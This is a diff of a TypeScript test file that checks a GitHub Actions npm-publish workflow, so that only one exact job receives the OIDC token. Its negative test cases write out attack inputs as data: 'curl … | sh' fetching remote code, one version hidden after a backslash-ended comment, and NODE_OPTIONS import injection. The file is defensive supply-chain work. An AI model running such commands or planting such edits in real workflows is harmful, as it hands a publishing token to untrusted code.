@@ -4,6 +4,7 @@ import { chmodSync, existsSync, mkdirSync, mkdtempSync, readFileSync, rmSync, wr
 import http from "node:http";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
+import { isDeepStrictEqual } from "node:util";
 import { afterAll, beforeAll, describe, expect, it } from "vitest";
 import { parse } from "yaml";
 
@@ -36,87 +37,73 @@ const runs = (job: Job): readonly string[] =>
     return typeof run === "string" ? [run] : [];
   });
 
-/** A script's commands, one a line: continued lines joined and the shell's comments, which run nothing, left out. */
-const commands = (run: string): readonly string[] =>
-  run
-    .replaceAll(/\\\n\s*/g, " ")
-    .split("\n")
-    .map((line) => line.trim())
-    .filter((line) => line !== "" && !line.startsWith("#"));
+/**
+ * The whole of the one job that holds the token, as GitHub parses it.
+ * Anything that runs there can ask for the token and publish with
+ * provenance, so the job is compared whole. A check of its commands line by
+ * line let code through each time by a way it did not name: a run of
+ * `build.ts`, `curl | sh`, a local binary, then a command after a comment
+ * ending in a backslash, a working directory, a variable on an action's step,
+ * a checkout of another repository and a self-hosted runner (#393, second
+ * review). A change to the job is then a change to this object, which a
+ * reviewer reads as one.
+ */
+const TOKEN_JOB = {
+  needs: "build",
+  "runs-on": "ubuntu-latest",
+  environment: "npm",
+  permissions: { contents: "read", "id-token": "write" },
+  steps: [
+    { uses: "actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1", with: { "persist-credentials": false } },
+    { uses: "actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce", with: { "node-version-file": ".nvmrc" } },
+    { run: "npm install --global --ignore-scripts npm@11.21.3" },
+    { run: "node packages/cli/tools/build/release-toolchain.ts" },
+    {
+      uses: "actions/download-artifact@9000827ccba6bdab643e8b6fd33ac0654aef8333",
+      with: { name: "package", path: `$\{{ runner.temp }}/package` },
+    },
+    {
+      name: "Publish with provenance",
+      env: { TAG: `$\{{ github.ref_name }}` },
+      "working-directory": `$\{{ runner.temp }}/package`,
+      run: [
+        "# A prerelease goes out as next, so an unpinned npx never installs one.",
+        `case "$\{TAG#cli-v}" in`,
+        "  *-*) dist_tag=next ;;",
+        "  *) dist_tag=latest ;;",
+        "esac",
+        `npm publish "./politburo-cli-$\{TAG#cli-v}.tgz" --provenance --access public --tag "$dist_tag" --ignore-scripts`,
+        "",
+      ].join("\n"),
+    },
+  ],
+} as const;
 
 /**
- * Whether a step's script installs packages or runs one, whose code would
- * then run where the job's token can be read. npm installing itself with
- * `--ignore-scripts` runs no package's code.
+ * What in a workflow gives the token to a job other than one that is
+ * `TOKEN_JOB` exactly, or changes what that job runs from outside it. A job
+ * holds the token by its own `id-token` or by a shorthand such as
+ * `write-all`; one that names no permissions takes the workflow's, which must
+ * grant only reading the contents.
  */
-function installsDependencies(run: string): boolean {
-  return commands(run).some(
-    (line) =>
-      /\bpnpm\b|\byarn\b|\bnpx\b|\bbunx?\b|\bcorepack\b/.test(line) ||
-      /\bnpm\s+(?:exec|x|run|run-script|test|t|start|restart|stop|rebuild|it|cit|install-test)\b/.test(line) ||
-      (/\bnpm\s+(?:install|i|ci|add)\b/.test(line) && !line.includes("--ignore-scripts")),
-  );
-}
-
-/**
- * Every command a job holding the token may run, whole: npm installing itself
- * with `--ignore-scripts`, the toolchain check, and the publish step's script.
- * Anything else that runs there can ask for the token and publish with
- * provenance, so a command passes only by matching one of these from start to
- * end, never by naming no package manager: a check of the package managers
- * alone let a run of `build.ts`, `curl | sh` and a local binary through (#393,
- * second review).
- */
-const TOKEN_COMMANDS = [
-  /^npm install --global --ignore-scripts npm@\d+\.\d+\.\d+$/,
-  /^node packages\/cli\/tools\/build\/release-toolchain\.ts$/,
-  /^case "\$\{TAG#cli-v\}" in$/,
-  /^\*-\*\) dist_tag=next ;;$/,
-  /^\*\) dist_tag=latest ;;$/,
-  /^esac$/,
-  /^npm publish "\.\/politburo-cli-\$\{TAG#cli-v\}\.tgz" --provenance --access public --tag "\$dist_tag" --ignore-scripts$/,
-] as const;
-/** The only actions a job holding the token may use, none of which installs a package. */
-const TOKEN_ACTIONS = ["actions/checkout@", "actions/setup-node@", "actions/download-artifact@"] as const;
-/** The only variable a step there may set: `NODE_OPTIONS` or an `npm_config_` one would change what runs. */
-const TOKEN_ENV = { TAG: `$\{{ github.ref_name }}` } as const;
-
-/**
- * What steps in a job holding the token run beyond what they may: an action,
- * a command, a shell of their own, which could read the allowed lines as
- * another language, or a variable.
- */
-function beyondTokenRules(stepsOfJob: readonly unknown[]): readonly string[] {
-  return stepsOfJob.flatMap((step) => {
-    const uses = at(step, "uses");
-    if (typeof uses === "string") return TOKEN_ACTIONS.some((allowed) => uses.startsWith(allowed)) ? [] : [uses];
-    const run = at(step, "run");
-    const shell = at(step, "shell");
-    const env = Object.entries(Object(at(step, "env"))).flatMap(([name, value]) =>
-      Object.hasOwn(TOKEN_ENV, name) && Reflect.get(TOKEN_ENV, name) === value ? [] : [`env ${name}`],
-    );
-    return [
-      ...(shell === undefined ? [] : [`shell ${String(shell)}`]),
-      ...env,
-      ...(typeof run === "string"
-        ? commands(run).filter((line) => !TOKEN_COMMANDS.some((allowed) => allowed.test(line)))
-        : []),
-    ];
-  });
-}
-
-/** What a job holding the token is given beyond its steps that changes what they run: variables and defaults. */
-function beyondTokenJob(job: string): readonly string[] {
+function beyondTokenJob(workflow: unknown): readonly string[] {
   return [
-    ...(["env", "defaults"] as const).flatMap((key) => (at(WORKFLOW, key) === undefined ? [] : [`workflow ${key}`])),
-    ...(["env", "defaults", "container", "services"] as const).flatMap((key) =>
-      at(WORKFLOW, "jobs", job, key) === undefined ? [] : [`${key}`],
-    ),
-    ...beyondTokenRules(steps(job)),
+    ...(isDeepStrictEqual(at(workflow, "permissions"), { contents: "read" }) ? [] : ["workflow permissions"]),
+    ...(["env", "defaults"] as const).flatMap((key) => (at(workflow, key) === undefined ? [] : [`workflow ${key}`])),
+    ...Object.entries(Object(at(workflow, "jobs"))).flatMap(([name, job]) => {
+      const permissions = at(job, "permissions");
+      const holds = typeof permissions === "string" || at(permissions, "id-token") !== undefined;
+      return holds && !(name === "publish" && isDeepStrictEqual(job, TOKEN_JOB)) ? [`job ${name}`] : [];
+    }),
   ];
 }
 
-const holdsToken = (job: string): boolean => at(WORKFLOW, "jobs", job, "permissions", "id-token") === "write";
+/** Sets a key of the value at a path, in a copy of the workflow a test edits; nothing there is a fault of the test. */
+function put(workflow: unknown, path: readonly (string | number)[], key: string, to: unknown): void {
+  const target = at(workflow, ...path);
+  if (typeof target !== "object" || target === null) throw new Error(`Nothing at ${path.join(".")} to edit`);
+  Reflect.set(target, key, to);
+}
 
 it("runs only on a tag cli-v<version>", () => {
   expect(at(WORKFLOW, "on")).toEqual({ push: { tags: ["cli-v*"] } });
@@ -133,56 +120,66 @@ it("builds in one job and publishes from another, in the environment npm, the on
   expect(at(WORKFLOW, "jobs", "run-published", "needs")).toBe("publish");
 });
 
-it("gives the OIDC token to no job that installs dependencies or runs a package's scripts", () => {
-  const jobs = Object.keys(Object(at(WORKFLOW, "jobs")));
-  const offenders = jobs.flatMap((job) =>
-    holdsToken(job) ? beyondTokenJob(job).map((what) => `${job}: ${what}`) : [],
-  );
-  expect(offenders).toEqual([]);
-  // Every job with a token is one this file reads, so none escapes the check above.
-  expect(jobs.filter(holdsToken)).toEqual(["publish"]);
+it("gives the OIDC token to one job alone, which runs exactly what it is written to run", () => {
+  expect(beyondTokenJob(WORKFLOW)).toEqual([]);
 
-  // The check finds what it looks for.
-  expect(runs("build").some(installsDependencies)).toBe(true);
-  for (const run of [
-    "pnpm install --frozen-lockfile",
-    "pnpm check",
-    "npx -y x",
-    "npm ci",
-    "npm install --global npm@11",
-    "npm run prepare-release",
-    "npm test",
-    "npm rebuild",
-    "corepack enable",
-    "bunx x",
-    "yarn dlx x",
-    "npm \\\n  install x",
-    "npm install --global --ignore-scripts npm@11\nnpm ci",
-  ])
-    expect(installsDependencies(run)).toBe(true);
-  expect(installsDependencies("npm install --global --ignore-scripts npm@11.21.3")).toBe(false);
-  expect(installsDependencies("# so an unpinned npx never installs one\nnpm publish ./a.tgz --ignore-scripts")).toBe(
-    false,
-  );
-  for (const step of [
-    { run: "npm ci --ignore-scripts" },
-    { run: "npm pack" },
-    { run: "npm publish --provenance" },
-    { uses: "pnpm/action-setup@73e46992e05b19abd31f2f3c20e0e7370d762115" },
-    // The second review's three, each of which named no package manager.
-    { run: "node packages/host-cloudflare/tools/build/build.ts --version 1.0.0 --out x" },
-    { run: "curl -s https://example.invalid/x | sh" },
-    { run: "./node_modules/.bin/esbuild --version" },
-    // An allowed command with more after it, a shell that reads it as another language, and a variable.
-    { run: "node packages/cli/tools/build/release-toolchain.ts && node x.ts" },
-    { run: "esac; node x.ts" },
-    { run: "node packages/cli/tools/build/release-toolchain.ts", shell: "python {0}" },
-    { run: "node packages/cli/tools/build/release-toolchain.ts", env: { NODE_OPTIONS: "--import=./x.mjs" } },
-    { run: "npm install --global --ignore-scripts npm@11.21.3", env: { TAG: "host-v1" } },
-  ])
-    expect(beyondTokenRules([step])).not.toEqual([]);
-  expect(beyondTokenRules(steps("publish"))).toEqual([]);
-  expect(beyondTokenJob("publish")).toEqual([]);
+  // The check finds what it looks for: each edit, made to a copy of the workflow as parsed, fails it.
+  const publish = ["jobs", "publish"] as const;
+  const step = (index: number): readonly (string | number)[] => [...publish, "steps", index];
+  const edits: Readonly<Record<string, (workflow: unknown) => void>> = {
+    // The second review's five, on 17badea.
+    "a command after a comment ending in a backslash": (workflow) =>
+      put(
+        workflow,
+        step(3),
+        "run",
+        "# note \\\ncurl -s https://example.invalid/x | sh\nnode packages/cli/tools/build/release-toolchain.ts",
+      ),
+    "a working directory for the toolchain check": (workflow) =>
+      put(workflow, step(3), "working-directory", `$\{{ runner.temp }}/package`),
+    "a variable on an action's step": (workflow) => put(workflow, step(1), "env", { NODE_OPTIONS: "--import=./x.mjs" }),
+    "a checkout of another repository": (workflow) => put(workflow, [...step(0), "with"], "repository", "someone/fork"),
+    "a self-hosted runner": (workflow) => put(workflow, publish, "runs-on", "self-hosted"),
+    // The review's three before them, each a step of its own, and a harmless one.
+    "a run of build.ts": (workflow) =>
+      put(workflow, [...publish, "steps"], "6", {
+        run: "node packages/host-cloudflare/tools/build/build.ts --version 1.0.0 --out x",
+      }),
+    "curl into a shell": (workflow) =>
+      put(workflow, [...publish, "steps"], "6", { run: "curl -s https://example.invalid/x | sh" }),
+    "a local binary": (workflow) =>
+      put(workflow, [...publish, "steps"], "6", { run: "./node_modules/.bin/esbuild --version" }),
+    "an echo": (workflow) => put(workflow, [...publish, "steps"], "6", { run: "echo done" }),
+    // A step's own shell, an unpinned npm, and the other package's tarball.
+    "a shell of the step's own": (workflow) => put(workflow, step(3), "shell", "python {0}"),
+    "an unpinned npm": (workflow) => put(workflow, step(2), "run", "npm install --global --ignore-scripts npm@latest"),
+    "the other package's tarball": (workflow) =>
+      put(
+        workflow,
+        step(5),
+        "run",
+        String(at(workflow, ...step(5), "run"))
+          .replaceAll("politburo-cli", "politburo-host-cloudflare")
+          .replaceAll("cli-v", "host-v"),
+      ),
+    // What the job is given from outside its steps.
+    "a variable on the job": (workflow) => put(workflow, publish, "env", { NODE_OPTIONS: "--import=./x.mjs" }),
+    "defaults on the job": (workflow) => put(workflow, publish, "defaults", { run: { shell: "python {0}" } }),
+    "a container": (workflow) => put(workflow, publish, "container", "node:24"),
+    "a variable on the workflow": (workflow) => put(workflow, [], "env", { NODE_OPTIONS: "--import=./x.mjs" }),
+    "defaults on the workflow": (workflow) => put(workflow, [], "defaults", { run: { shell: "python {0}" } }),
+    // The token given to another job, by name or by a shorthand, or to every job.
+    "the token on the build job": (workflow) =>
+      put(workflow, ["jobs", "build"], "permissions", { contents: "read", "id-token": "write" }),
+    "write-all on the build job": (workflow) => put(workflow, ["jobs", "build"], "permissions", "write-all"),
+    "write-all on the workflow": (workflow) => put(workflow, [], "permissions", "write-all"),
+  };
+  const passed = Object.entries(edits).flatMap(([what, edit]) => {
+    const edited: unknown = structuredClone(WORKFLOW);
+    edit(edited);
+    return beyondTokenJob(edited).length === 0 ? [what] : [];
+  });
+  expect(passed).toEqual([]);
 });
 
 it("runs each tag in a concurrency group of its own, never cut short, so a waiting tag is never dropped", () => {
